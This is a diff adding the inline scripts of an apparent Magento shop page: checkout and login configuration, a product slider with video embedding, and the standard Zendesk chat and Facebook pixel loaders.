+        window.checkout = {"shoppingCartUrl":"https:\/\/techniice.com\/checkout\/cart\/","checkoutUrl":"https:\/\/techniice.com\/checkout\/","updateItemQtyUrl":"https:\/\/techniice.com\/checkout\/sidebar\/updateItemQty\/","removeItemUrl":"https:\/\/techniice.com\/checkout\/sidebar\/removeItem\/","imageTemplate":"Magento_Catalog\/product\/image_with_borders","baseUrl":"https:\/\/techniice.com\/","minicartMaxItemsVisible":5,"websiteId":"1","maxItemsToDisplay":10,"customerLoginUrl":"https:\/\/techniice.com\/customer\/account\/login\/","isRedirectRequired":false,"autocomplete":"off","captcha":{"user_login":{"isCaseSensitive":false,"imageHeight":50,"imageSrc":"https:\/\/techniice.com\/media\/captcha\/base\/2792e2883d00ded9032c4323c70632e0.png","refreshUrl":"https:\/\/techniice.com\/captcha\/refresh\/","isRequired":true},"guest_checkout":{"isCaseSensitive":false,"imageHeight":50,"imageSrc":"https:\/\/techniice.com\/media\/captcha\/base\/ca9af7c44f02a8fa1611663578420ab9.png","refreshUrl":"https:\/\/techniice.com\/captcha\/refresh\/","isRequired":true}}};
+    
+
+	require(['jquery','magiccart/easing','magicmenu']);
+
+
+    require([
+        'jquery',
+        'magiccart/slick',
+        'alothemes',
+        ], function($, slick){
+            // var magicslider  = $('. .magicslider');
+            // if(magicslider.length) $('head').append(magicproduct(magicslider, '.item'));
+
+            var el  = $('.alo-content-880196409 .magicslider');
+            var iClass = '.alo-item';
+            var options = el.data();
+            if(iClass === undefined){
+                el.children().addClass('alo-item');
+                iClass = '.alo-item';
+            }
+            var selector = el.selector;
+            var classes = selector + ' '+ iClass;
+            var padding = options.padding;
+            var style = padding ? classes + '{float: left; padding-left: '+padding+'px; padding-right:'+padding+'px} ' + selector + '{margin-left: -'+padding+'px; margin-right: -'+padding+'px}' : '';
+            if(options.slidesToShow){
+                el.on('init', function(event, slick){
+                    var video = $(this).find('.external-video');
+                    video.click(function(event) {
+                        var $this = $(this);
+                        var img = $this.find('img');
+                        event.preventDefault();
+                        var url = $(this).data('video');
+                        url = url.replace("://vimeo.com/", "://player.vimeo.com/video/");
+                        url = url.replace("://www.youtube.com/watch?v=", "://youtube.com/embed/");
+                        url = url + '?autoplay=1&badge=0';
+                        var iframe = '<iframe class="iframe-video" src="' + url + '" width="' + img.width() + '" height="' + img.height()  + '" frameborder="0" webkitallowfullscreen mozallowfullscreen allowfullscreen></iframe>'; 
+                        $this.append(iframe).addClass('embed');
+                        img.hide();
+                    });
+                });
+
+                var slider = el.slick(options);
+                el.on('beforeChange', function(){
+                    var video = $(this).find('.external-video');
+                    video.removeClass('embed').find('img').show();
+                    video.find('.iframe-video').remove()
+                });
+                slider.on( "click", ".item", function() {
+                    el.slick('slickSetOption', "autoplay",false,false);
+                }); 
+            }
+
+    });
+
+    // require([
+    //     'jquery',
+    //     'fotorama/fotorama',
+    // ], function ($, fotorama) {
+    //     $('.fotorama').fotorama({
+    //         width: 700,
+    //         maxwidth: '100%',
+    //     });
+    // });
+
+
+
+        window.authenticationPopup = {"autocomplete":"off","customerRegisterUrl":"https:\/\/techniice.com\/customer\/account\/create\/","customerForgotPasswordUrl":"https:\/\/techniice.com\/customer\/account\/forgotpassword\/","baseUrl":"https:\/\/techniice.com\/"};
+    
+
+	require([
+		'jquery',
+		'magiccart/slick',
+		'magicproduct'
+		], function($, slick, magicproduct){
+			$(".alo-content-808902330").magicproduct({
+				selector : ".alo-content-808902330", // Selector product grid
+			});
+		});
+
+
+	require([
+		'jquery',
+		'magiccart/slick',
+		'magicproduct'
+		], function($, slick, magicproduct){
+			$(".alo-content-149815557").magicproduct({
+				selector : ".alo-content-149815557", // Selector product grid
+			});
+		});
+
+/*<![CDATA[*/window.zEmbed||function(e,t){var n,o,d,i,s,a=[],r=document.createElement("iframe");window.zEmbed=function(){a.push(arguments)},window.zE=window.zE||window.zEmbed,r.src="javascript:false",r.title="",r.role="presentation",(r.frameElement||r).style.cssText="display: none",d=document.getElementsByTagName("script"),d=d[d.length-1],d.parentNode.insertBefore(r,d),i=r.contentWindow,s=i.document;try{o=s}catch(e){n=document.domain,r.src='javascript:var d=document.open();d.domain="'+n+'";void(0);',o=s}o.open()._l=function(){var e=this.createElement("script");n&&(this.domain=n),e.id="js-iframe-async",e.src="https://assets.zendesk.com/embeddable_framework/main.js",this.t=+new Date,this.zendeskHost="wamasoftware.zendesk.com",this.zEQueue=a,this.body.appendChild(e)},o.write('<body onload="document._l();">'),o.close()}();
+/*]]>*/
+
+!function(f,b,e,v,n,t,s){if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+n.callMethod.apply(n,arguments):n.queue.push(arguments)};if(!f._fbq)f._fbq=n;
+n.push=n;n.loaded=!0;n.version='2.0';n.queue=[];t=b.createElement(e);t.async=!0;
+t.src=v;s=b.getElementsByTagName(e)[0];s.parentNode.insertBefore(t,s)}(window,
+document,'script','https://connect.facebook.net/en_US/fbevents.js');
+
+fbq('init', '137817800300403');
+fbq('track', 'PageView');
+
+
+
+
